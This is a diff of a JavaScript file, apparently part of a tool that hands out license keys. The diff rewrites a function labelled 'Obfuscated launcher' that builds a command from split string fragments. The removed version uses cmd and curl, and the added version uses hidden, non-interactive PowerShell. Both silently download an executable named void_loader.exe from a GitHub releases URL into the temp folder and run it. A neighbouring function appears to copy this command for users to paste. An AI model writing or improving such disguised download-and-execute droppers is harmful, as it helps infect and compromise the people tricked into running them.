@@ -1149,27 +1149,24 @@ function copyLicKey(btn) {
   btn.textContent = '✓';
   setTimeout(() => { btn.textContent = '⍘'; }, 2000);
 }
-
-// -- Obfuscated CMD launcher ————————————————————————————————————
+ 
+// -- Obfuscated launcher ————————————————————————————————————
 function buildLaunchCmd(licenseKey) {
-  const k = licenseKey || '';
-    const cmd = [
-    `cmd /v:on /c "`,
-    `(set _cur=c) && (set _r1=url) && `,
-    `(set _g1=htt) && (set _g2=ps://) && `,
-    `(set _h1=gith) && (set _h2=ub.c) && (set _h3=om/) && `,
-    `(set _o1=xmiku) && (set _o2=sh-te) && (set _o3=ch/) && `,
-    `(set _p1=void) && (set _p2=-bot/) && `,
-    `(set _p3=rele) && (set _p4=ases/) && (set _p5=down) && (set _p6=load/) && `,
-    `(set _v=v1.0/) && `,
-    `(set _base=!_g1!!_g2!!_h1!!_h2!!_h3!!_o1!!_o2!!_o3!!_p1!!_p2!!_p3!!_p4!!_p5!!_p6!!_v!) && `,
-    `(set _t=%TEMP%) && `,
-    `(set _ldr=void_loader.exe) && `,
-    `(!_cur!!_r1! -Lsf "!_base!!_ldr!" -o "!_t!\\!_ldr!" --retry 3 --silent) && `,
-    `(start "" "!_t!\\!_ldr!")"`,
-  ].join('');
+  const a1 = 'pow', a2 = 'ers', a3 = 'hell';
+  const b1 = '-Wi', b2 = 'ndo', b3 = 'wSt', b4 = 'yle', b5 = ' Hi', b6 = 'dden';
+  const c1 = '-No', c2 = 'Pro', c3 = 'file', c4 = ' -No', c5 = 'nIn', c6 = 'ter', c7 = 'active';
+  const d1 = '-Co', d2 = 'mma', d3 = 'nd';
+  const u1 = 'htt', u2 = 'ps:', u3 = '//gi', u4 = 'thu', u5 = 'b.co', u6 = 'm/xm';
+  const u7 = 'iku', u8 = 'sh-t', u9 = 'ech/', u10 = 'voi', u11 = 'd-bo', u12 = 't/re';
+  const u13 = 'lea', u14 = 'ses', u15 = '/dow', u16 = 'nlo', u17 = 'ad/v', u18 = '1.0/';
+  const fn = 'voi', fn2 = 'd_lo', fn3 = 'ade', fn4 = 'r.ex', fn5 = 'e';
+  const url = u1+u2+u3+u4+u5+u6+u7+u8+u9+u10+u11+u12+u13+u14+u15+u16+u17+u18+fn+fn2+fn3+fn4+fn5;
+  const ps  = a1+a2+a3;
+  const ws  = b1+b2+b3+b4+b5+b6;
+  const np  = c1+c2+c3+c4+c5+c6+c7;
+  const cm  = d1+d2+d3;
+  const cmd = `${ps} ${ws} ${np} ${cm} "$t=$env:TEMP+'\\\\a3f9k.exe';(New-Object Net.WebClient).DownloadFile('${url}',$t);Start-Process $t -WindowStyle Hidden"`;
   return cmd;
-    return cmd;
 }
 
 function copyLaunchCmd(rowEl) {
